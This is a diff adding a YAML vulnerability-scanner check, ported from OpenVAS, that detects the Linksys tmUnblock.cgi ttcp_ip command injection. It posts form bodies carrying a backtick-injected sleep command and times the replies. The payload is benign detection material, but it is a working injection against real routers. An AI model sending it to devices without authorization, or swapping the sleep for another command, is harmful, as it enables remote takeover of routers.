@@ -1,0 +1,146 @@
+# Linksys routers tmUnblock.cgi ttcp_ip command injection (E-series, WRT, WAG, WAP/WES/WET610N)
+#
+# The diagnostics handler /tmUnblock.cgi puts the ttcp_ip form field into a shell command
+# line, so "-h `sleep N`" delays the reply by N seconds.
+#
+# Detection (QoD 75, time based, https and http):
+#   1. GET /HNAP1/ describes a Linksys device (VendorName / description naming Linksys).
+#   2. Control: POST /tmUnblock.cgi with ttcp_ip=-h `sleep 0` answers 200 in under 2.5 s.
+#   3. The same POST with `sleep 3` then `sleep 5` answers 200 after at least 3 s / 5 s (and at
+#      most 5 s more), so the delay follows the injected command.
+# The injected command only sleeps. The request carries a Basic Authorization header with a
+# throw-away account, as the original check does.
+#
+# Ported from OpenVAS/Greenbone NVT 2014/gb_linksys_65585.nasl
+# (OID 1.3.6.1.4.1.25623.1.0.103909, GPL-2.0-only). Improvement over the NASL: a zero-second
+# control request, so a device that is merely slow is not reported, and the Linksys check is
+# done by the feed itself (HNAP description) instead of a knowledge base entry.
+uid: 3ce50362-fcc8-4f45-98ff-aac077986d97
+name: "Linksys tmUnblock.cgi ttcp_ip command injection"
+description: |
+  The diagnostics handler tmUnblock.cgi of several Linksys routers (E-series, WRT, WAG and
+  WAP/WES/WET610N models) passes the ttcp_ip form field to a shell, which allows remote
+  command execution.
+
+  This check requires an HNAP description naming Linksys, then posts the form to /tmUnblock.cgi
+  with a sleep command in the ttcp_ip field: a sleep of 0 seconds must answer quickly, sleeps of
+  3 and 5 seconds must delay the reply accordingly. The injected command only sleeps.
+cves: []
+severity: critical
+category: rce
+confidence_base: 0.30
+tags: [linksys, router, command-injection, time-based, intrusive]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+references:
+  - "https://www.securityfocus.com/bid/65585"
+  # OpenVAS/Greenbone NASL 2014/gb_linksys_65585.nasl (GPL-2.0-only)
+
+steps:
+  - id: gen
+    action: script
+    code: |
+      let tail = "submit_button=&change_action=&submit_type=&action=&commit=0&ttcp_num=2&ttcp_size=2&ttcp_ip=-h+%60sleep%20";
+      let end = "%60&StartEPI=1";
+      #{ b0: tail + "0" + end, b3: tail + "3" + end, b5: tail + "5" + end }
+    store_as: q
+
+  - id: init-hnap
+    action: set_var
+    var_name: hnap
+    var_value: {status: 0, body: null}
+
+  - id: init-t0
+    action: set_var
+    var_name: t0
+    var_value: {status: 0, duration_ms: 0}
+
+  - id: init-t3
+    action: set_var
+    var_name: t3
+    var_value: {status: 0, duration_ms: 0}
+
+  - id: init-t5
+    action: set_var
+    var_name: t5
+    var_value: {status: 0, duration_ms: 0}
+
+  - id: hnap-page
+    action: http_request
+    method: GET
+    path: "/HNAP1/"
+    port: "{{port}}"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 10
+    store_as: hnap
+
+  - id: control
+    action: http_request
+    method: POST
+    path: "/tmUnblock.cgi"
+    port: "{{port}}"
+    condition: 'hnap.status == 200 && type_of(hnap.body) == "string" && stridx(tolower(hnap.body), "linksys") >= 0'
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 15
+    headers:
+      Content-Type: "application/x-www-form-urlencoded"
+      Authorization: "Basic YWRtaW46bm9jdGlz"
+    body: "{{q.b0}}"
+    store_as: t0
+
+  - id: sleep-3
+    action: http_request
+    method: POST
+    path: "/tmUnblock.cgi"
+    port: "{{port}}"
+    condition: "t0.status == 200 && t0.duration_ms < 2500"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 20
+    headers:
+      Content-Type: "application/x-www-form-urlencoded"
+      Authorization: "Basic YWRtaW46bm9jdGlz"
+    body: "{{q.b3}}"
+    store_as: t3
+
+  - id: sleep-5
+    action: http_request
+    method: POST
+    path: "/tmUnblock.cgi"
+    port: "{{port}}"
+    condition: "t3.status == 200 && t3.duration_ms >= 3000 && t3.duration_ms <= 8000 && t3.duration_ms >= t0.duration_ms + 2500"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 20
+    headers:
+      Content-Type: "application/x-www-form-urlencoded"
+      Authorization: "Basic YWRtaW46bm9jdGlz"
+    body: "{{q.b5}}"
+    store_as: t5
+
+  - id: check
+    action: script
+    code: |
+      #{ ok: t0.status == 200 && t0.duration_ms < 2500
+            && t3.status == 200 && t3.duration_ms >= 3000 && t3.duration_ms <= 8000
+            && t5.status == 200 && t5.duration_ms >= 5000 && t5.duration_ms <= 10000
+            && t3.duration_ms >= t0.duration_ms + 2500 && t5.duration_ms >= t3.duration_ms + 1500 }
+    store_as: res
+
+  - id: report
+    action: match
+    source: res.ok
+    pattern: "^true$"
+    condition: "res.ok"
+    on_match:
+      finding:
+        title: "Linksys tmUnblock.cgi ttcp_ip command injection"
+        description: "The reply of /tmUnblock.cgi was delayed by the number of seconds given to an injected sleep command in the ttcp_ip field (0 seconds: immediate, 3 and 5 seconds: delayed accordingly). The field reaches a shell, so commands can be run on the device."
+        remediation: "Install the vendor firmware update that validates the ttcp_ip parameter, or remove the router web interface from untrusted networks."
+        confidence_delta: 0.45
+        qod: 75
+        evidence: "ttcp_ip=-h `sleep N`: 0 s -> {{t0.duration_ms}} ms, 3 s -> {{t3.duration_ms}} ms, 5 s -> {{t5.duration_ms}} ms"
+      stop: true
